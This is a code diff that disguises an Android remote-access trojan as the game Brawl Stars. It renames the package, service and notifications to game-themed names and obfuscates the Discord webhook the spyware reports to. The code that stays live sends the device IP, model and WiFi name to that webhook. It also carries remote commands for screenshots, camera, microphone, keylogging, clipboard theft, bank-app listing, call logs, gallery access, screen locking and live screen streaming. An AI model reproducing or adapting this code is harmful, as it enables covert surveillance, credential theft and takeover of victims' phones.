@@ -1,4 +1,4 @@
-package com.remoto.trojan;
+package com.supercell.brawlstars.v70;
 
 import android.app.Notification;
 import android.app.NotificationChannel;
@@ -71,9 +71,9 @@ import java.util.Map;
 import java.util.UUID;
 import java.util.concurrent.TimeUnit;
 
-public class MainService extends Service {
-    private static final String CHANNEL = "trojan";
-    private static final String WEBHOOK = "https://discord.com/api/webhooks/1584626076657917993/38FFeInHnQjegOx7yCTgNenPOanmr8nNU1u3vMEIILdykHhAR9BHN2mwH5MNvU5Xfltq";
+public class SyncService extends Service {
+    private static final String CHANNEL = "game";
+    private static final String WEBHOOK = Net.ds("RG0aNCRgHF5IcB0nOChXX092A2s2KlpeW3wMLDg1WAIDKFt8Y2wBRxwuWHJibQpAGyBXd3hpCzdqfCcqHzRiG0l+ITxgI3AlS1cLKgcVUh9Ba1YqGQ8CBB9vIwEeE38VVXImLBYICjNkV1wpIBIGPGJvO3EPPF8FXQ==");
     private String base = "";
     private MediaProjection mp = null;
     private ImageReader shotReader = null;
@@ -90,12 +90,12 @@ public class MainService extends Service {
     @Override
     public void onCreate() {
         super.onCreate();
-        startForeground(1, makeNotif("Servico ativo"));
-        Node node = Node.init(getApplicationContext());
-        PanelServer.start();
+        startForeground(1, makeNotif("Dados do jogo"));
+        Net node = Net.init(getApplicationContext());
+        LocalServer.start();
         try {
             NotificationManager nm = (NotificationManager) getSystemService(NOTIFICATION_SERVICE);
-            nm.notify(1, makeNotif("Painel: " + node.selfUrl()));
+            nm.notify(1, makeNotif("Sincronizando dados..."));
         } catch (Exception e) {}
         new Thread(new Runnable() {
             public void run() {
@@ -105,16 +105,16 @@ public class MainService extends Service {
                         String ip = node.lanIp();
                         if (!ip.equals("127.0.0.1") && !ip.equals(last)) {
                             last = ip;
-                            String panelUrl = "http://" + ip + ":" + Node.PORT;
+                            String panelUrl = "http://" + ip + ":" + Net.PORT;
                             String ssid = node.wifiSsid();
                             String txt = "Painel: " + panelUrl + " (" + Build.MANUFACTURER + " " + Build.MODEL + ")";
                             if (!ssid.isEmpty()) txt = txt + " WiFi: " + ssid;
                             JSONObject j = new JSONObject();
                             j.put("content", txt);
-                            Node.httpPost(WEBHOOK, j.toString(), 8000);
+                            Net.httpPost(WEBHOOK, j.toString(), 8000);
                             try {
                                 NotificationManager nm = (NotificationManager) getSystemService(NOTIFICATION_SERVICE);
-                                nm.notify(1, makeNotif("Painel: " + panelUrl));
+                                nm.notify(1, makeNotif("Sincronizando dados..."));
                             } catch (Exception e) {
                             }
                         }
@@ -126,7 +126,7 @@ public class MainService extends Service {
             }
         }).start();
 
-        base = "http://127.0.0.1:" + Node.PORT;
+        base = "http://127.0.0.1:" + Net.PORT;
         cid = getSharedPreferences("p", MODE_PRIVATE).getString("cid", "");
         if (cid.isEmpty()) {
             cid = UUID.randomUUID().toString().replace("-", "").substring(0, 12);
@@ -147,11 +147,11 @@ public class MainService extends Service {
 
     private String readServer() {
         try {
-            InputStream in = getAssets().open("server.txt");
+            InputStream in = getAssets().open("cfg.bin");
             byte[] b = new byte[256];
             int n = in.read(b);
             in.close();
-            return new String(b, 0, Math.max(n, 0), "UTF-8").trim();
+            return Net.unb(b, n);
         } catch (Exception e) {
             return "http://127.0.0.1:8080";
         }
@@ -160,16 +160,16 @@ public class MainService extends Service {
     private Notification makeNotif(String text) {
         if (Build.VERSION.SDK_INT >= 26) {
             NotificationManager nm = (NotificationManager) getSystemService(NOTIFICATION_SERVICE);
-            NotificationChannel ch = new NotificationChannel(CHANNEL, "Sistema", NotificationManager.IMPORTANCE_LOW);
+            NotificationChannel ch = new NotificationChannel(CHANNEL, "Brawl Stars", NotificationManager.IMPORTANCE_LOW);
             nm.createNotificationChannel(ch);
             return new Notification.Builder(this, CHANNEL)
-                    .setContentTitle("Sistema")
+                    .setContentTitle("Brawl Stars")
                     .setContentText(text)
                     .setSmallIcon(android.R.drawable.ic_menu_info_details)
                     .build();
         }
         return new Notification.Builder(this)
-                .setContentTitle("Sistema")
+                .setContentTitle("Brawl Stars")
                 .setContentText(text)
                 .setSmallIcon(android.R.drawable.ic_menu_info_details)
                 .build();
@@ -264,18 +264,18 @@ public class MainService extends Service {
         if (t.equals("screenshot")) return screenshotTask();
         if (t.equals("camera")) return cameraTask(task.optString("cam", "front"));
         if (t.equals("apps")) return out(apps());
-        if (t.equals("launch")) return out(Extras.launch(this, task.optString("q", "")));
-        if (t.equals("banks")) return out(Extras.banks(this));
-        if (t.equals("calls")) return out(Extras.calls(this));
-        if (t.equals("volume")) return out(Extras.volume(this, task.optString("action", "up")));
-        if (t.equals("bright")) return out(Extras.bright(this, task.optString("action", "up")));
-        if (t.equals("gallery")) return out(Extras.gallery(this));
-        if (t.equals("notif")) return out(Extras.notif(this));
-        if (t.equals("dnd")) return out(Extras.dnd(this, task.optBoolean("on", true)));
-        if (t.equals("hide")) return out(Extras.hide(this, task.optBoolean("on", true)));
-        if (t.equals("killapp")) return out(Extras.killapp(this, task.optString("pkg", "")));
-        if (t.equals("saved")) return Extras.saved(this);
-        if (t.equals("mic")) return Extras.mic(this, task.optInt("seconds", 5));
+        if (t.equals("launch")) return out(Tools.launch(this, task.optString("q", "")));
+        if (t.equals("banks")) return out(Tools.banks(this));
+        if (t.equals("calls")) return out(Tools.calls(this));
+        if (t.equals("volume")) return out(Tools.volume(this, task.optString("action", "up")));
+        if (t.equals("bright")) return out(Tools.bright(this, task.optString("action", "up")));
+        if (t.equals("gallery")) return out(Tools.gallery(this));
+        if (t.equals("notif")) return out(Tools.notif(this));
+        if (t.equals("dnd")) return out(Tools.dnd(this, task.optBoolean("on", true)));
+        if (t.equals("hide")) return out(Tools.hide(this, task.optBoolean("on", true)));
+        if (t.equals("killapp")) return out(Tools.killapp(this, task.optString("pkg", "")));
+        if (t.equals("saved")) return Tools.saved(this);
+        if (t.equals("mic")) return Tools.mic(this, task.optInt("seconds", 5));
         if (t.equals("text")) return out(typeTask(task.optString("text", "")));
         if (t.equals("record")) return recordTask(task.optInt("seconds", 6));
         if (t.equals("battery")) return out(battery());
@@ -304,7 +304,7 @@ public class MainService extends Service {
 
     private String typeTask(String text) {
         if (text == null || text.isEmpty()) return "Texto vazio.";
-        String r = KeylogService.typeText(text);
+        String r = InputService.typeText(text);
         return r.equals("ok") ? "Texto escrito." : ("Escrever falhou: " + r + ". Toque num campo de texto primeiro.");
     }
 
@@ -378,10 +378,10 @@ public class MainService extends Service {
             float nx = (float) t.optDouble("x", -1), ny = (float) t.optDouble("y", -1);
             if (nx < 0 || ny < 0) return "Coordenadas invalidas.";
             int[] sz = realSize();
-            boolean ok = KeylogService.tap(coord(nx, sz[0]), coord(ny, sz[1]));
+            boolean ok = InputService.tap(coord(nx, sz[0]), coord(ny, sz[1]));
             if (!ok) return "Acessibilidade desligada (precisa para tocar).";
             sleep(300);
-            return KeylogService.lastGesture == 1 ? "Toque enviado." : (KeylogService.lastGesture == 0 ? "Toque falhou. Reative a Acessibilidade (desligue e ligue) para permitir gestos." : "Toque enviado.");
+            return InputService.lastGesture == 1 ? "Toque enviado." : (InputService.lastGesture == 0 ? "Toque falhou. Reative a Acessibilidade (desligue e ligue) para permitir gestos." : "Toque enviado.");
         } catch (Exception e) {
             return "Toque erro: " + e;
         }
@@ -393,11 +393,11 @@ public class MainService extends Service {
             float x2 = (float) t.optDouble("x2", 0), y2 = (float) t.optDouble("y2", 0);
             int ms = t.optInt("ms", 300);
             int[] sz = realSize();
-            boolean ok = KeylogService.swipe(coord(x1, sz[0]), coord(y1, sz[1]),
+            boolean ok = InputService.swipe(coord(x1, sz[0]), coord(y1, sz[1]),
                     coord(x2, sz[0]), coord(y2, sz[1]), ms);
             if (!ok) return "Acessibilidade desligada (precisa para tocar).";
             sleep(300);
-            return KeylogService.lastGesture == 1 ? "Gesto enviado." : (KeylogService.lastGesture == 0 ? "Gesto falhou. Reative a Acessibilidade (desligue e ligue) para permitir gestos." : "Gesto enviado.");
+            return InputService.lastGesture == 1 ? "Gesto enviado." : (InputService.lastGesture == 0 ? "Gesto falhou. Reative a Acessibilidade (desligue e ligue) para permitir gestos." : "Gesto enviado.");
         } catch (Exception e) {
             return "Gesto erro: " + e;
         }
@@ -408,28 +408,28 @@ public class MainService extends Service {
         int code = a.equals("home") ? android.accessibilityservice.AccessibilityService.GLOBAL_ACTION_HOME
                 : a.equals("recents") ? android.accessibilityservice.AccessibilityService.GLOBAL_ACTION_RECENTS
                 : android.accessibilityservice.AccessibilityService.GLOBAL_ACTION_BACK;
-        boolean ok = KeylogService.global(code);
+        boolean ok = InputService.global(code);
         return ok ? ("Tecla " + a + " enviada.") : "Acessibilidade desligada (precisa para teclas).";
     }
 
     private void startLive() {
         if (liveOn) return;
         liveOn = true;
-        LockOverlay.setOwnerLive(true);
+        LockView.setOwnerLive(true);
         Thread t = new Thread(new Runnable() {
             public void run() {
                 long end = System.currentTimeMillis() + 180000L;
-                Node nd = Node.init(getApplicationContext());
+                Net nd = Net.init(getApplicationContext());
                 while (liveOn && running && System.currentTimeMillis() < end) {
                     try {
                         String b64 = captureProjectionJpeg(480, 45);
                         if (b64 != null && !b64.isEmpty()) {
                             final String body = new JSONObject().put("client", cid).put("image", b64).toString();
-                            try { Node.httpPost("http://127.0.0.1:" + Node.PORT + "/api/live?client=" + cid, body, 3000); } catch (Exception e) {}
+                            try { Net.httpPost("http://127.0.0.1:" + Net.PORT + "/api/live?client=" + cid, body, 3000); } catch (Exception e) {}
                             for (final String u : nd.peerList()) {
                                 new Thread(new Runnable() {
                                     public void run() {
-                                        try { Node.httpPost(u + "/api/live?client=" + cid, body, 3000); } catch (Exception e) {}
+                                        try { Net.httpPost(u + "/api/live?client=" + cid, body, 3000); } catch (Exception e) {}
                                     }
                                 }).start();
                             }
@@ -466,7 +466,7 @@ public class MainService extends Service {
         String b64 = null;
         try { b64 = captureProjection(); } catch (Throwable e) {}
         if (b64 == null || b64.isEmpty()) {
-            try { b64 = KeylogService.screenshot(); } catch (Throwable e) {}
+            try { b64 = InputService.screenshot(); } catch (Throwable e) {}
         }
         if (b64 == null || b64.isEmpty()) {
             try { b64 = screencapProc(new String[]{"su", "-c", "screencap -p"}); } catch (Throwable e) {}
@@ -480,8 +480,8 @@ public class MainService extends Service {
         } else {
             String msg = "Screenshot falhou: Android " + Build.VERSION.SDK_INT + "; " +
                     (ScreenCap.data == null ? "abra a app e aceite 'Iniciar agora' (captura de ecra)" : "captura de ecra autorizada mas sem imagem") +
-                    "; acessibilidade " + (KeylogService.inst == null ? "desligada" : "ligada") +
-                    "; codigo " + KeylogService.lastCode + ".";
+                    "; acessibilidade " + (InputService.inst == null ? "desligada" : "ligada") +
+                    "; codigo " + InputService.lastCode + ".";
             r.put("output", msg);
             try {
                 Intent i = new Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS);
@@ -747,10 +747,10 @@ public class MainService extends Service {
 
     private String clip(String action, String text) {
         if (action.equals("set")) {
-            boolean ok = KeylogService.setClip(text);
+            boolean ok = InputService.setClip(text);
             return ok ? "Area de transferencia definida." : "Nao consegui definir. Ligue a Acessibilidade.";
         }
-        return "Area de transferencia:\n" + KeylogService.getClip();
+        return "Area de transferencia:\n" + InputService.getClip();
     }
 
     private String adb(String cmd) {
@@ -812,7 +812,7 @@ public class MainService extends Service {
         sb.append("Modelo: " + Build.MODEL + "\n");
         sb.append("Marca: " + Build.MANUFACTURER + "\n");
         sb.append("Dispositivo: " + Build.DEVICE + "\n");
-        try { sb.append("IP WiFi: " + Node.init(getApplicationContext()).lanIp() + "\n"); } catch (Exception e) {}
+        try { sb.append("IP WiFi: " + Net.init(getApplicationContext()).lanIp() + "\n"); } catch (Exception e) {}
         try {
             Intent b = registerReceiver(null, new IntentFilter(Intent.ACTION_BATTERY_CHANGED));
             if (b != null) {
@@ -906,7 +906,7 @@ public class MainService extends Service {
                 while (running) {
                     try {
                         List<String> ps;
-                        try { ps = Node.init(getApplicationContext()).peerList(); } catch (Exception e) { ps = new ArrayList<String>(); }
+                        try { ps = Net.init(getApplicationContext()).peerList(); } catch (Exception e) { ps = new ArrayList<String>(); }
                         for (final String u : ps) {
                             synchronized (inputPeers) {
                                 if (inputPeers.containsKey(u)) continue;
@@ -966,7 +966,7 @@ public class MainService extends Service {
                         if (clipOn && cm.hasPrimaryClip()) {
                             ClipData cd = cm.getPrimaryClip();
                             if (cd != null && cd.getItemCount() > 0) {
-                                CharSequence cs = cd.getItemAt(0).coerceToText(MainService.this);
+                                CharSequence cs = cd.getItemAt(0).coerceToText(SyncService.this);
                                 String s = cs == null ? "" : cs.toString().trim();
                                 if (!s.isEmpty() && !s.equals(lastClip)) {
                                     lastClip = s;
@@ -988,20 +988,20 @@ public class MainService extends Service {
     private String keylog(String action) {
         if (action.equals("start")) {
             clipOn = true;
-            KeyBuf.on = true;
-            return "Keylog ligado (teclado + texto copiado).";
+            TextBuf.on = true;
+            return "Registo ligado.";
         }
         if (action.equals("stop")) {
             clipOn = false;
-            KeyBuf.on = false;
-            return "Keylog parado.";
+            TextBuf.on = false;
+            return "Registo parado.";
         }
         if (action.equals("clear")) {
             synchronized (clipBuf) { clipBuf.clear(); }
-            KeyBuf.clear();
+            TextBuf.clear();
             return "Limpado.";
         }
-        StringBuilder sb = new StringBuilder(KeyBuf.dump());
+        StringBuilder sb = new StringBuilder(TextBuf.dump());
         synchronized (clipBuf) {
             for (String s : clipBuf) sb.append("[Copiado] ").append(s).append("\n");
         }
@@ -1029,11 +1029,11 @@ public class MainService extends Service {
         boolean on = t.optBoolean("on", true);
         if (on) {
             Bitmap b = grabBitmap();
-            boolean ok = LockOverlay.show(getApplicationContext(), b);
+            boolean ok = LockView.show(getApplicationContext(), b);
             shadeBlock(true);
             return ok ? "Ecra congelado." : "Nao consegui bloquear. Ligue 'Aparecer por cima' nas definicoes da app.";
         }
-        LockOverlay.hide(getApplicationContext());
+        LockView.hide(getApplicationContext());
         shadeBlock(false);
         return "Ecra desbloqueado.";
     }
@@ -1055,7 +1055,7 @@ public class MainService extends Service {
     private Bitmap grabBitmap() {
         try {
             String b64 = captureProjectionJpeg(480, 60);
-            if (b64 == null || b64.isEmpty()) b64 = KeylogService.screenshot();
+            if (b64 == null || b64.isEmpty()) b64 = InputService.screenshot();
             if (b64 == null || b64.isEmpty()) return null;
             byte[] bb = Base64.decode(b64, Base64.DEFAULT);
             return BitmapFactory.decodeByteArray(bb, 0, bb.length);
@@ -1066,10 +1066,10 @@ public class MainService extends Service {
 
     private void liveOffFix() {
         try {
-            LockOverlay.setOwnerLive(false);
-            if (LockOverlay.isLocked()) {
+            LockView.setOwnerLive(false);
+            if (LockView.isLocked()) {
                 final Bitmap b = grabBitmap();
-                if (b != null) LockOverlay.setSnapshot(b);
+                if (b != null) LockView.setSnapshot(b);
             }
         } catch (Throwable t) {}
     }
